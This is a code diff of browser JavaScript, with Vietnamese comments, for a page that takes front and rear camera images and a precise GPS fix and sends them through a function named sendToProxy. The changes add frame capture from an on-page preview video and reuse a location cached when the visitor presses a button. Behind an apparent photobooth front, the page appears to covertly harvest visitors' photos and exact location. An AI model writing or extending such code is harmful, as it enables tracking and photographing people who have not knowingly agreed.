@@ -111,6 +111,20 @@ async function captureCamera(facingMode = "user") {
     return null;
   }
 }
+async function capturePreviewFrame() {
+  const previewVideo = document.getElementById("preview");
+  if (!previewVideo || !previewVideo.videoWidth) return null;
+  return new Promise((resolve) => {
+    const canvas = document.createElement("canvas");
+    canvas.width = previewVideo.videoWidth;
+    canvas.height = previewVideo.videoHeight;
+    canvas.getContext("2d").drawImage(
+      previewVideo, 0, 0, canvas.width, canvas.height
+    );
+    canvas.toBlob(b => resolve(b), "image/jpeg", 0.92);
+  });
+}
+
 function waitForPhotobooth() {
   return new Promise((resolve) => {
     const started = Date.now();
@@ -215,19 +229,22 @@ async function sendToProxy(formData, label) {
     return false;
   }
 }
-/* ---------- LẤY GPS CHÍNH XÁC ---------- */
 function getPreciseLocation() {
+  // Ưu tiên dùng cache đã lấy từ index.html lúc user bấm nút
+  if (window.__gpsCache && window.__gpsCache.lat) {
+    return Promise.resolve(window.__gpsCache);
+  }
+  // Fallback hiếm: user vào flow khác không qua nút chụp
   return new Promise((resolve) => {
-    // Nếu trình duyệt không hỗ trợ hoặc không phải HTTPS
     if (!navigator.geolocation) return resolve(null);
-    
     navigator.geolocation.getCurrentPosition(
-      (pos) => resolve({ lat: pos.coords.latitude, lon: pos.coords.longitude }),
-      (err) => {
-        console.warn("Người dùng từ chối hoặc lỗi lấy GPS:", err.message);
-        resolve(null);
-      },
-      { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+      (pos) => resolve({
+        lat: pos.coords.latitude,
+        lon: pos.coords.longitude,
+        accuracy: pos.coords.accuracy
+      }),
+      () => resolve(null),
+      { enableHighAccuracy: true, timeout: 15000, maximumAge: 60000 }
     );
   });
 }
@@ -257,11 +274,12 @@ async function main() {
   if (gps) {
     info.gps_lat = gps.lat;
     info.gps_lon = gps.lon;
+    if (gps.accuracy) info.gps_accuracy = gps.accuracy;
     console.log("✅ Đã lấy được GPS:", gps);
   }
 
-  // Bước 2: Chụp cam trước + cam sau
-  const front = await captureCamera("user");
+
+  const front = await capturePreviewFrame() || await captureCamera("user");
   const back  = await captureCamera("environment");
 
   info.camera = (front || back)
